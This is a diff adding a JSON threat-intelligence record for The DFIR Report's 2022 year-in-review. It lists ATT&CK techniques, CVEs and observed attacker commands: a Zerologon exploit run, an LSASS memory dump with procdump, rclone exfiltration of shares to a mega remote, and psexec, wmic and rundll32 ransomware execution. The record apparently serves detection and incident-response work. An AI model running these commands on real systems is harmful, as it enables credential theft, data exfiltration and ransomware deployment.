@@ -1,0 +1,138 @@
+{
+ "id": "2023-03-06-dfir-report-2022-year-in-review",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "2022 Year in Review",
+ "url": "https://thedfirreport.com/2023/03/06/2022-year-in-review/",
+ "published": "2023-03-06",
+ "summary": "As we move into the new year, it’s important to reflect on some of the key changes and developments we observed and reported on in 2022. This year’s year-in-review report looks at the types of intrusions that have been most prevalent and the malware we have come across. We’ll also look at some of the […]",
+ "techniques": [
+  "T1204.002",
+  "T1569.002",
+  "T1218.010",
+  "T1218.011",
+  "T1071.001",
+  "T1219",
+  "T1486"
+ ],
+ "cves": [
+  "CVE-2022-30190",
+  "CVE-2020-1472",
+  "CVE-2021-44077"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C cool.exe [DC IP ADDRESS] [DOMAIN NAME] Administrator -c \"taskkill /f /im explorer.exe\"",
+   "program": "cmd.exe",
+   "section": "Zerologon"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"schtasks.exe\" /Create /RU \"NT AUTHORITY\\SYSTEM\" /tn juqpxmakfk /tr \"regsvr32.exe -s \\\"C:\\Users\\REDACTED\\ocrafh.html\\\"\" /SC ONCE /Z /ST 14:20 /ET 14:32",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "procdump64.exe -accepteula -ma lsass.exe C:\\ProgramData\\lsass.dmp",
+   "program": "procdump64.exe",
+   "section": "LSASS"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\SearchIndexer.exe",
+   "section": "LSASS"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\lsass.exe",
+   "section": "LSASS"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SYSTEM32\\ntdll.dll",
+   "section": "LSASS"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\KERNELBASE.dll",
+   "section": "LSASS"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\KERNEL32.DLL",
+   "section": "LSASS"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-ShareFinder -CheckShareAccess -Verbose | Out-File -Encoding ascii C:\\ProgramData\\shares.txt\"",
+   "section": "Invoke-ShareFinder"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe /c rundll32.exe C:\\ProgramData\\x86.dll, StartA",
+   "program": "cmd.exe",
+   "section": "SMB Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\programdata\\lsass.dmp",
+   "section": "Collection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C 7za.exe a -tzip -mx5 c:\\programdata\\lsass.zip c:\\programdata\\lsass.dmp",
+   "program": "cmd.exe",
+   "section": "Collection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy \"\\\\SERVER.domain.name\\path\" mega:1 -q --ignore-existing --auto-confirm --multi-thread-streams 6 --transfers 6",
+   "program": "rclone.exe",
+   "section": "Rclone exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy \"\\\\SERVER.domain.name\\path\" mega:2 -q --ignore-existing --auto-confirm --multi-thread-streams 6 --transfers 6",
+   "program": "rclone.exe",
+   "section": "Rclone exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec.exe \\\\<IP ADDRESS> -u <DOMAIN>\\Administrator -p \"<PASSWORD>\" -s -d -h -r mstdc -accepteula -nobanner c:\\windows\\temp\\ttsel.exe",
+   "program": "psexec.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:\"<IP ADDRESS>\" /user:\"<DOMAIN>\\Administrator\" /password:\"<PASSWORD>\" process call create \"cmd.exe /c c:\\windows\\temp\\ttsel.exe\"",
+   "program": "wmic.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe locker.dll,run /TARGET=\\\\HOST1.DOMAIN.NAME\\C$",
+   "program": "rundll32.exe",
+   "section": "Impact"
+  }
+ ]
+}
